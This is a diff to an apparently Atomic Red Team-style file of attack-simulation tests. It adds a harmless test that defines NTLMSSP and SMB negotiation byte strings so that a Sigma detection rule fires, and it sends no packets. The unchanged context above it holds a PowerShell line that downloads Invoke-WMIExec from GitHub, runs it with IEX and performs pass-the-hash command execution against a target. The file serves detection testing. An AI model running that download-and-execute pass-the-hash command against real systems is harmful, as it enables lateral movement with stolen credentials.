@@ -113,3 +113,20 @@ atomic_tests:
       [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
       IEX (IWR 'https://raw.githubusercontent.com/Kevin-Robertson/Invoke-TheHash/01ee90f934313acc7d09560902443c18694ed0eb/Invoke-WMIExec.ps1' -UseBasicParsing);Invoke-WMIExec -Target #{target} -Username #{user_name} -Hash #{ntlm} -Command #{command}
     name: powershell
+- name: PowerShell Script Block With NTLMSSP and SMB Negotiation Byte Strings
+  auto_generated_guid: 975e3798-e7b1-571b-addc-bb0f19ec15a6
+  description: |
+    PowerShell pass-the-hash tools such as Invoke-SMBExec and Invoke-SMBClient build the SMB and NTLMSSP negotiation packets by hand from byte arrays and name the packet parts `NTLMSSPNegotiate` and `NegotiateSMB`.
+    The test only defines those strings and byte arrays in a script block (the `NTLMSSP\0` signature and the SMB2 dialect string) without opening any network connection, so that the script block logging event contains the content the rule looks for.
+    Requires PowerShell script block logging.
+    Exercises the Sigma rule "Suspicious NTLMSSP Or SMB Negotiation Bytes In PowerShell Script".
+    References: https://github.com/Kevin-Robertson/Invoke-TheHash/blob/153ca54a744489434d5a4257189e8a20bd28ecec/Invoke-SMBExec.ps1 and https://github.com/elastic/detection-rules/blob/f4ef34b1c996da53880053dd497ca546c1b0bbfa/rules/windows/credential_access_posh_relay_tools.toml
+  supported_platforms:
+  - windows
+  executor:
+    command: |
+      $packetName = "NTLMSSPNegotiate NegotiateSMB"
+      $ntlmsspSignature = 0x4e,0x54,0x4c,0x4d,0x53,0x53,0x50,0x00
+      $smbDialect = 0x53,0x4d,0x42,0x20,0x32,0x2e,0x30,0x30,0x32
+      Write-Host "$packetName : $($ntlmsspSignature.Count) and $($smbDialect.Count) bytes defined, no packet is sent"
+    name: powershell
